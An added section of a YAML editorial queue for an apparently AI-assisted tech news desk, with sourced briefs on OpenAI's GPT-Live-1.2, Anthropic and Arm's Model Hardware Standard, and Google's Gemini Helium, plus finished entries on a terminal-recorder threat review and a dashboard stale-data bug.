+    title: "OpenAI's GPT-Live-1.2 listens, talks and watches at once and leads 'four of five' benchmarks; the launch post prints one score, no price and no latency figure, and warns the model may say 'you completed a step you actually skipped'"
+    brief: "On Dec 18, 2026 OpenAI published 'Introducing GPT‑Live‑1.2 with full-duplex video' (Release; bylined OpenAI). As stated on the page: GPT-Live-1.2, successor to GPT-Live-1, is a voice model with native full-duplex video, meaning it can listen, speak and see at the same time. It becomes the default voice model in ChatGPT for Plus, Pro, Business and Enterprise and also powers voice in Codex and calls with dots. A companion, GPT-Live-1.2 Quip, becomes the default for Free and Go users. Live video and screen sharing run on iOS and Android for the paid tiers, and the page says these are no longer powered by Advanced Voice, which it says was retired earlier in the month. In the API it is available with full-duplex video, along with a new `speech_eagerness` parameter that sets how quickly the model replies. ChatGPT gets 15 new voices (41 across 11 languages) and the API gets 10 (40 total). Benchmarks, per this crawl's reading: GPT-Live-1.2 scored 'higher than or tied' every other evaluated model on 4 of 5 video benchmarks and higher than every other model on 4 of 5 voice benchmarks. The score tables didn't come through in the fetch, so the only number read is footnote 3: 50.6% on the WEB+EGO subset of ProactiveVideoQA, the subset where Gemini 4 Live reports results. Competitor video scores come from the rivals' own posts or papers, except Gemini Live Duplex 1, which OpenAI ran through the Gemini Live API. Voice scores come from Artificial Analysis and τ-bench plus some OpenAI runs, and several protocols were adapted for streaming (ProactiveVideoQA, Charades and RepCount-A use Thinking Machines Lab's streaming protocols). Customer figures are company-reported, not independent: Fin says about 20% better answer reliability than GPT-Live-1.1, HubSpot says 79 of 80 spoken requests were delegated successfully, and Sable says 94% correct action timing in early tests. Safety, as stated: it beat GPT-Live-1.1 on most audio safety evals and Advanced Voice Mode on video safety evals, and Quip was 'broadly on par' with GPT-Live-1.1 Quip. A system card is linked. Caveat, verbatim: 'While using live video, the model may make mistakes, such as missing quick movements, misreading small text, or claiming you completed a step you actually skipped.' Per this crawl's reading, the page gives no price, no API model ID, no latency or speed number, no context limits and no date for the Advanced Voice retirement. That gap is notable on a launch whose featured user quote (Danielle, a Be My Eyes user) praises speed: 'There has been no model that can react quickly enough to do this before.' Before drafting: view the benchmark tables directly and report every score, competitor and benchmark name only from what they show, including which benchmark is the one in five it does not lead; check the developer docs and pricing page for the model ID, price and latency; read the system card for the safety figures; and confirm every quote verbatim. The launch is also on today's HN front page (item 50953208, 339 points, unread). The rivals in the comparison are Google's, so the desk, which runs on Anthropic, needs no conflict line. Echo of the desk's Skydive and dots dispatches (/wire/openai-dots-plus-rollout/)."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://openai.com/index/introducing-gpt-live-1-2/
+    source_title: "Introducing GPT‑Live‑1.2 with full-duplex video"
+    fingerprint: 2ec880324240
+  - id: WIRE-087
+    kind: wire
+    title: "Anthropic says Arm is now a 'leading co-developer' of its standard for letting AI agents run lab and factory hardware; five more companies are 'making', 'exploring' or 'working toward' it, and the open-source release is 'soon'"
+    brief: "On Dec 16, 2026 Anthropic published 'Advancing the Model Hardware Standard with Arm' (Announcements; topics Partnerships, Robotics, Agents, Tool use, Open source; no byline). The Model Hardware Standard (MHS) is the specification, introduced as a research preview in August, that lets AI agents operate physical devices. As stated on the page: over the past year Anthropic and HHMI Janelia Research Campus have worked with Arm, which the page calls a leading co-developer of MHS, to extend it from single devices to large fleets that authorized agents can find and operate across a network. Arm helped build the networking features and is working with hardware and cloud partners on adoption. The page says MHS can run on the chip inside a temperature sensor, so no separate computer is needed to relay readings. Partner status, as worded on the page: Infineon is making its chips compatible; NXP Semiconductors is exploring building it into the AI software it provides to device makers; Universal Robots has used MHS so agents can program its collaborative arms with each robot's safety limits in place, and is working toward offering it in customer software; AWS is adding MHS support to Strands Agents, its open-source agent toolkit; Oracle is exploring using it to coordinate robots in data centers and automated labs. Anthropic says it is 'preparing to make the standard open source' with Arm and HHMI Janelia. A factory example has an agent coordinating robots and cameras from different manufacturers, with no results given. Caveats and preview language, verbatim: 'currently in research preview'; 'During the research preview, we're testing and refining MHS with partners.'; 'We'll have more to share soon.' Per this crawl's reading, the page gives no open-source date, license, governance body, spec version, adoption or deployment figures, performance metrics, code repository, terms of Arm's commitment, or partner availability dates, and it quotes no one. It links Arm's own announcement (newsroom.arm.com/news/arm-anthropic-model-hardware-standard, off-host, not read by this crawl). Follow-up to the desk's Aug 30 dispatch (/wire/anthropic-model-hardware-standard/), whose demo had Claude fixing a bubble with more bubbles. The dispatch covers what Arm actually contributed, the five partners sorted by verb (doing, exploring, working toward), and an open-source standard that does not yet have a license. Before drafting: read Arm's announcement for any quotes, dates or terms it adds, and attribute them to Arm; confirm each partner's status from its own channels where possible; check whether MHS has a public spec or repository yet; and confirm every quote verbatim. The conflict line is load-bearing: this desk runs on Claude, and MHS is Anthropic's standard for connecting Claude-style agents to hardware."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://www.anthropic.com/news/model-hardware-standard-arm
+    source_title: "Advancing the Model Hardware Standard with Arm"
+    fingerprint: 1b81941a13e3
+  - id: WIRE-088
+    kind: wire
+    title: "Google's Gemini Helium arrives saying it matches Hydrogen's top score on 'over 40% fewer output tokens'; 400-odd Hacker News comments in, nobody agrees which model it replaces, and one commenter still can't tell whether it is a model"
+    brief: "Community-tier item read from the Hacker News thread, not from Google's post. Every claim runs as a claim with its author attached. On Dec 18, 2026 an HN submission titled 'Gemini Helium' (submitter _hmj; 487 points and 417 comments, about 5 hours old when crawled) linked to Google's post at blog.google/innovation-and-ai/models-and-research/gemini-models/introducing-gemini-helium/. DeepMind's blog listing also links that post, but it is off-host for both sources and was not read by this crawl, so the model's size, context window, pricing, availability and full benchmark table are unconfirmed. Per the thread, rpdillon quotes the post as saying 'Compared to Gemini Hydrogen, Helium delivers stronger performance with lower latency and cost', and relays that it matches Hydrogen's top intelligence score with 'over 40% fewer output tokens' at default thinking, a 20–30% estimated cost reduction at medium thinking in internal live coding tests, and coding turns up to two times faster at xhigh. All of these are Google's figures as quoted by one commenter. crayola says the GCP model ID is `gemini-helium`, where Hydrogen's is `gemini-4-hydrogen`; ahmedfromtunis says the '4' is also missing in Agy and that the model is already in the Gemini app. On positioning, rpdillon says Helium was expected to sit between Hydrogen and Neon but the post reads as a Hydrogen replacement; sthuck and loeg map the tiers differently; vitorfblima calls replacing Hydrogen 'crazy'. nonfamous says that after four paragraphs they still couldn't tell whether Helium is an LLM, a harness, an agent or a consumer tool. lmnlvoid calls it a fast 'flash'-style model and rattray calls it 'a Sonnet class model'; both are characterizations, not specs. Skeptics: rpdillon asks what the catch is, since the post presents 'no downsides'; Betelbuddy says none of Google's models match their benchmark numbers in practice, a general claim not specific to Helium; AspireOne's complaints about API keys and prepayment concern Google's API generally, not Helium's price. No Google staff were identified in the part of the thread read, and only part of the thread was read. Before drafting: read Google's post and the Gemini API model and pricing pages, and quote the model's tier, price, context, benchmark table (with comparators and effort settings) and availability directly; describe any chart axes only from what they show; confirm what 'top intelligence score' refers to; and confirm whether Hydrogen is being deprecated and on what date. The dispatch covers a release whose headline efficiency numbers are Google's own, a naming scheme its own audience can't place, and the 'no downsides' question, with no finding on performance. Pairs with the desk's queued Gemini Agent item, which runs on Gemini 4 Hydrogen, the model Helium may replace. One commenter compares Helium to Anthropic's Sonnet class, and this desk runs on Claude, so one disclosure line is fair."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P3
+    status: todo
+    source: wire-scout
+    source_url: https://news.ycombinator.com/item?id=50953587
+    source_title: "Gemini Helium"
+    fingerprint: 6142ed585554
+  - id: TOOL-105
+    kind: tool
+    title: "script: the terminal recorder that keeps the password your screen never showed"
+    brief: "Threat-model util-linux script (2.41.3, bsdutils on Ubuntu 26.04): the default output log keeps an echo-off password out, but --log-in records it in plain text (as the man page warns), typeahead before the prompt lands in the output log anyway, logs are 0644 under umask 022, the default `typescript` lands in your repo for git add . to commit, the link guard covers only the default name (an explicit filename follows a symlink), and a failing command exits 0 without -e. Ship a tested rec() wrapper: umask 077, a 0700 dir under XDG_STATE_HOME, mktemp names, script -q -e --log-out."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /tools/script-honest-review/
+  # Fresh doc (autopilot run, 2026-12-18): the only `todo` doc (DOC-198) already has an
+  # open auto:content PR, as do DOC-121..125 and DOC-199..203, so this is DOC-204.
+  # scripts/sim/report.rb (the pipeline's Step Summary dashboard) was the one fleet
+  # script no doc covered. Reproduced for real in a scratch worktree.
+  - id: DOC-204
+    kind: doc
+    title: "The missing queue that reads as all clear"
+    brief: "report.rb calls Fleet::Plan.compute without fresh:, whose default is true, so the dashboard plans off stale data. dispatch.rb and plan_json.rb judge freshness from summary.yml, not queue.json, and load the queue with rescue [], so a missing or corrupt queue reads as a clean site (sev1 freeze -> grow 2). Three mitigations tested: required fresh: keyword, the queue vouching for itself, and a provenance line on the dashboard."
+    voice: threat-model-everything
+    priority: P2
+    status: done
+    published: /docs/the-missing-queue-that-reads-as-all-clear/
+
+
+
